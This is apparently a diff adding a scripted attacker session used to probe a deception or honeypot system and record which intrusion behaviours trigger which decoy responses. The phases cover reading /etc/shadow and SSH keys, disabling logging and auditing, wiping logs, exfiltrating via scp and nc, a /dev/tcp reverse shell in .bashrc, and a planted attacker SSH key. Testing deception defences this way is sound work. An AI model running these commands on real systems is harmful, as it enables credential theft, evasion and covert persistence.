@@ -1,0 +1,94 @@
+# =====================================================================
+# ROUND C — THE BAITER               role: trigger archaeology
+# =====================================================================
+# Objective: reach the RARE deception actions. Round 4's record showed
+# present_persistence_hook served once in 205 turns and offer_network_path
+# five times, while expose_file_share dominated. This round builds the
+# INTENT each rare action is supposed to answer for — established presence,
+# defence impairment, exfiltration interest, persistence — and records
+# which trigger produces which action.
+#
+# Phase 1: orientation (baseline posture)
+id; whoami; hostname; uname -a; uptime
+ls -la /root; cat /etc/passwd; df -h; ps aux
+
+# Phase 2: network interest (expect offer_network_path)
+cat /etc/hosts
+ss -tlnp
+ip addr
+ping -c1 10.0.0.5
+curl http://10.0.0.5/
+curl http://fileserver/
+curl http://169.254.169.254/latest/meta-data/
+nc -zv 10.0.0.5 22
+ssh deploy@10.0.0.5
+
+# Phase 3: privilege work (established presence, not scanning)
+sudo -l
+sudo -i
+id
+su deploy
+id
+cat /etc/sudoers
+ls -la /root/.ssh
+
+# Phase 4: defence impairment (expect degrade_defences)
+systemctl status rsyslog
+systemctl stop rsyslog
+service auditd stop
+setenforce 0
+iptables -F
+history -c
+> /var/log/auth.log
+rm -f /var/log/syslog
+systemctl stop apparmor
+killall rsyslogd
+
+# Phase 5: credential and data access (expect expose_credential_store)
+cat /etc/shadow
+cat /root/.ssh/id_ed25519
+find / -name "*.pem" -o -name "id_rsa" 2>/dev/null
+cat /root/system-info.txt
+cat /root/users.txt
+
+# Phase 6: staging and exfiltration interest
+mkdir -p /root/stage
+echo loot > /root/stage/loot.txt
+tar czf /root/stage/loot.tgz /root/stage 2>&1
+gzip /root/stage/loot.txt 2>&1
+ls -la /root/stage
+curl -X POST http://10.0.0.5/upload
+scp /etc/shadow deploy@fileserver:/tmp/ 2>&1
+nc 10.0.0.5 4444 2>&1
+
+# Phase 7: persistence (expect present_persistence_hook)
+cat /etc/crontab
+ls -la /etc/cron.d
+crontab -l
+crontab -e 2>&1
+echo "* * * * * /root/stage/loot.sh" >> /var/spool/cron/crontabs/root
+echo "bash -i >& /dev/tcp/10.0.0.5/4444 0>&1" >> /root/.bashrc
+echo 'export PATH=/root/stage:$PATH' >> /root/.profile
+cat /root/.bashrc | tail -2
+ls -la /etc/systemd/system
+systemctl list-unit-files --type=service 2>&1 | head -5
+cat /etc/rc.local 2>&1
+at now + 1 minute 2>&1
+echo "ssh-rsa AAAA attacker@evil" >> /root/.ssh/authorized_keys
+cat /root/.ssh/authorized_keys | tail -2
+systemctl enable backup-agent 2>&1
+
+# Phase 8: established presence — work normally, do NOT pogo-stick
+cd /root; pwd
+ls -la
+cat /etc/hostname
+echo "maintenance window"
+date
+cd /var/log; ls -la; cd /root
+cat /root/.bash_history | tail -3
+
+# Phase 9: the A/B check — what did the box ADD during all that?
+ls -la /root
+ls -la /root/shared 2>&1
+ls -la /etc/systemd/system
+cat /root/internal_hosts.txt 2>&1
